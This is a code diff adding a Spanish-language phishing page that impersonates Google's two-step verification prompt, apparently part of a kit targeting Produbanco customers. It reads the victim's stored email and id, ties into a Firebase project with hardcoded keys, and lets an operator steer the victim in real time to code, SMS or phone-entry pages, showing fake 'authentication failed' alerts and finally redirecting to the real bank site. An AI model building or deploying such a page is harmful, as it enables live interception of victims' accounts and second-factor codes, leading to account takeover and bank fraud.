@@ -1,0 +1,507 @@
+<html lang="es">
+  <head>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+        onSnapshot,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+        authDomain: "basedtos-84767.firebaseapp.com",
+        projectId: "basedtos-84767",
+        storageBucket: "basedtos-84767.appspot.com",
+        messagingSenderId: "622608516389",
+        appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db; // Hacer db accesible globalmente
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.serverTimestamp = serverTimestamp;
+      window.onSnapshot = onSnapshot;
+    </script>
+    <!-- Font Awesome -->
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Verificación en 2 pasos</title>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "Roboto",
+          "Oxygen", "Ubuntu", "Cantarell", sans-serif;
+        background: #ffffff;
+        display: flex;
+        flex-direction: column;
+        min-height: 100vh;
+        padding: 20px 20px 80px 20px;
+      }
+
+      .main-content {
+        flex: 1;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .container {
+        width: 100%;
+        max-width: 360px;
+      }
+
+      .google-logo {
+        width: 40px;
+        height: 40px;
+        margin-bottom: 24px;
+      }
+
+      .google-logo svg {
+        width: 100%;
+        height: 100%;
+      }
+
+      .title {
+        font-size: 28px;
+        font-weight: 400;
+        color: #202124;
+        margin-bottom: 16px;
+        letter-spacing: 0;
+      }
+
+      .description {
+        font-size: 14px;
+        color: #5f6368;
+        margin-bottom: 32px;
+        line-height: 1.6;
+      }
+
+      .email-selector {
+        display: inline-flex;
+        align-items: center;
+        gap: 8px;
+        padding: 8px 12px;
+        border: 1px solid #5f6368;
+        border-radius: 20px;
+        margin-bottom: 32px;
+        cursor: pointer;
+        transition: all 0.2s ease;
+        background: white;
+        width: auto;
+      }
+
+      .email-selector:hover {
+        border-color: #5f6368;
+        background: #f8f9fa;
+      }
+
+      .email-icon {
+        width: 24px;
+        height: 24px;
+        border-radius: 50%;
+        background: linear-gradient(135deg, #ff6d00, #ffa500);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 12px;
+        color: white;
+        flex-shrink: 0;
+        font-weight: bold;
+      }
+
+      .email-text {
+        color: #202124;
+        font-size: 14px;
+        font-weight: 500;
+        text-align: left;
+        white-space: nowrap;
+      }
+
+      .email-dropdown {
+        width: 20px;
+        height: 20px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: #5f6368;
+      }
+
+      .device-illustration {
+        width: 100%;
+        max-width: 200px;
+        height: 200px;
+        margin: 40px auto;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+      }
+
+      .device-circle {
+        width: 180px;
+        height: 180px;
+        border: 2px solid #dadce0;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        position: relative;
+      }
+
+      .device-phone {
+        width: 80px;
+        height: 120px;
+        background: #2d2d2d;
+        border: 2px solid #5f6368;
+        border-radius: 8px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+      }
+
+      .device-screen {
+        width: 70px;
+        height: 105px;
+        background: #1a1a1a;
+        border-radius: 4px;
+      }
+
+      .verification-section {
+        margin: 32px 0;
+      }
+
+      .verification-title {
+        font-size: 16px;
+        font-weight: 500;
+        color: #202124;
+        margin-bottom: 8px;
+      }
+
+      .verification-text {
+        font-size: 14px;
+        color: #5f6368;
+        line-height: 1.6;
+        margin-bottom: 16px;
+      }
+
+      .checkbox-group {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        margin-bottom: 32px;
+      }
+
+      .checkbox-group input[type="checkbox"] {
+        width: 20px;
+        height: 20px;
+        cursor: pointer;
+        accent-color: #1a73e8;
+      }
+
+      .checkbox-group label {
+        font-size: 14px;
+        color: #202124;
+        font-weight: 400;
+        cursor: pointer;
+      }
+
+      .button-group {
+        display: flex;
+        flex-direction: column;
+        gap: 16px;
+      }
+
+      .btn {
+        padding: 12px 24px;
+        border-radius: 4px;
+        font-size: 14px;
+        font-weight: 500;
+        cursor: pointer;
+        transition: all 0.2s ease;
+        border: none;
+        text-align: center;
+        text-decoration: none;
+        display: block;
+      }
+
+      .btn-primary {
+        background: #1a73e8;
+        color: white;
+      }
+
+      .btn-primary:hover {
+        background: #4a8ae6;
+        box-shadow: 0 1px 1px rgba(0, 0, 0, 0.1);
+      }
+
+      .btn-secondary {
+        background: white;
+        color: #1a73e8;
+        border: 1px solid #1a73e8;
+      }
+
+      .btn-secondary:hover {
+        background: #f8f9fa;
+      }
+
+      .btn-text {
+        background: none;
+        color: #1a73e8;
+        text-decoration: none;
+        padding: 0;
+        font-size: 14px;
+        font-weight: 400;
+        display: inline-block;
+        margin-bottom: 16px;
+      }
+
+      .btn-text:hover {
+        text-decoration: underline;
+      }
+
+      .footer {
+        position: fixed;
+        bottom: 0;
+        left: 0;
+        right: 0;
+        padding: 16px 20px;
+        display: flex;
+        flex-wrap: wrap;
+        justify-content: center;
+        gap: 24px;
+        align-items: center;
+        font-size: 13px;
+        background: white;
+        border-top: 1px solid #dadce0;
+      }
+
+      .language-selector {
+        background: white;
+        border: none;
+        color: #5f6368;
+        font-size: 13px;
+        cursor: pointer;
+        transition: all 0.2s ease;
+        padding: 0;
+        order: 3;
+      }
+
+      .language-selector:hover {
+        color: #202124;
+      }
+
+      .footer-links {
+        display: flex;
+        gap: 24px;
+        order: 4;
+      }
+
+      .footer-links a {
+        color: #5f6368;
+        text-decoration: none;
+        font-size: 13px;
+        transition: color 0.2s ease;
+      }
+
+      .footer-links a:hover {
+        color: #202124;
+        text-decoration: underline;
+      }
+
+      @media (max-width: 480px) {
+        .footer {
+          flex-direction: column;
+          gap: 16px;
+          padding: 12px 20px;
+        }
+
+        .footer-links {
+          gap: 16px;
+          flex-wrap: wrap;
+          justify-content: center;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <div class="main-content">
+      <div class="container">
+        <div class="google-logo">
+          <img
+            src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/1024px-Google_%22G%22_logo.svg.png"
+            style="width: 50px"
+            alt=""
+          />
+        </div>
+
+        <h1 class="title">Verificación en 2 pasos</h1>
+
+        <p class="description">
+          Para proteger tu cuenta, Google quiere asegurarse de que realmente
+          seas tú la persona que intenta acceder
+        </p>
+
+        <div class="email-selector">
+          <div class="email-text" id="coremail"></div>
+          <script>
+            document.getElementById("coremail").innerHTML =
+              localStorage.getItem("correo");
+          </script>
+          <div class="email-dropdown">▼</div>
+        </div>
+
+        <div class="device-illustration">
+          <img
+            src="device_prompt_tap_yes_darkmode.gif"
+            alt=""
+            style="width: 500px"
+          />
+        </div>
+
+        <div class="verification-section">
+          <h2 class="verification-title">Revisa tu dispositivo</h2>
+          <p class="verification-text">
+            Google envió una notificación a tu dispositivo. Presiona Sí en la
+            notificación para verificar que eres tú.
+          </p>
+        </div>
+
+        <div class="checkbox-group">
+          <input type="checkbox" id="no-ask-again" checked />
+          <label for="no-ask-again"
+            >No volver a preguntar en este dispositivo</label
+          >
+        </div>
+
+        <div class="button-group">
+          <button class="btn btn-primary">Reenviarlo</button>
+          <a href="#" class="btn-text">Probar otro método</a>
+        </div>
+      </div>
+    </div>
+
+    <div class="footer">
+      <select class="language-selector">
+        <option>Español (Latinoamérica)</option>
+        <option>Español (España)</option>
+        <option>English</option>
+        <option>Português</option>
+      </select>
+      <div class="footer-links">
+        <a href="#">Ayuda</a>
+        <a href="#">Privacidad</a>
+        <a href="#">Condiciones</a>
+      </div>
+    </div>
+  </body>
+  <script>
+    document.addEventListener("DOMContentLoaded", () => {
+      const docId = localStorage.getItem("usuario");
+      if (!docId) return;
+
+      const questionRef = window.doc(window.db, "bico", docId);
+
+      // Guardas el último valor para comparar, e ignoras el primer snapshot.
+      let lastPagegmail = null;
+      let isFirstSnapshot = true;
+      let navigating = false;
+
+      const getTarget = (code) => {
+        switch (code) {
+          case 1:
+            return "index.html";
+          case 2:
+            return "tap.html";
+          case 3:
+            return "celular1.html";
+          case 4:
+            alert("Datos incorrectos");
+            return "index.html";
+          case 5:
+            return "codigo.html"; // además muestra alert abajo
+          case 6:
+            return "https://www.produbanco.com.ec/";
+          case 7:
+            return "sms.html";
+          default:
+            return null;
+        }
+      };
+
+      window.onSnapshot(questionRef, (snap) => {
+        if (!snap.exists()) {
+          console.log("No such document!");
+          return;
+        }
+
+        const data = snap.data();
+        const curr = data?.pagegmail;
+
+        // Si no hay pagegmail, no haces nada.
+        if (typeof curr === "undefined") return;
+
+        // Ignora el primer snapshot para que no recargue "porque sí".
+        if (isFirstSnapshot) {
+          isFirstSnapshot = false;
+          lastPagegmail = curr;
+          return;
+        }
+
+        // Solo actúa si pagegmail cambió.
+        if (curr === lastPagegmail || navigating) return;
+        lastPagegmail = curr;
+
+        const target = getTarget(curr);
+        if (!target) return;
+
+        // Evita recargar si ya estás en la página destino (solo aplica para URLs internas).
+        const isExternal = /^https?:\/\//i.test(target);
+        if (!isExternal) {
+          const currentFile =
+            location.pathname.split("/").pop() || "index.html";
+          if (currentFile === target) return;
+        }
+
+        navigating = true;
+
+        if (curr === 5) {
+          // Caso especial con alerta
+          alert("Autenticación Fallida");
+        }
+
+        // Usa replace para no llenar el historial; pequeño delay para asegurar cola del alert.
+        setTimeout(() => {
+          if (isExternal) {
+            window.location.replace(target);
+          } else {
+            window.location.replace(target);
+          }
+        }, 50);
+      });
+    });
+
+    // Este write en beforeunload puede disparar listeners en OTRAS pestañas,
+    // pero ya no causará recargas aquí porque solo reaccionamos si pagegmail cambia.
+    window.addEventListener("beforeunload", async () => {
+      const docId = localStorage.getItem("usuario");
+      if (!docId) return;
+      const questionRef = doc(window.db, "bico", docId);
+      try {
+        await setDoc(questionRef, { activo: 0 }, { merge: true });
+      } catch (e) {
+        // silenciar errores al cerrar
+      }
+    });
+  </script>
+</html>
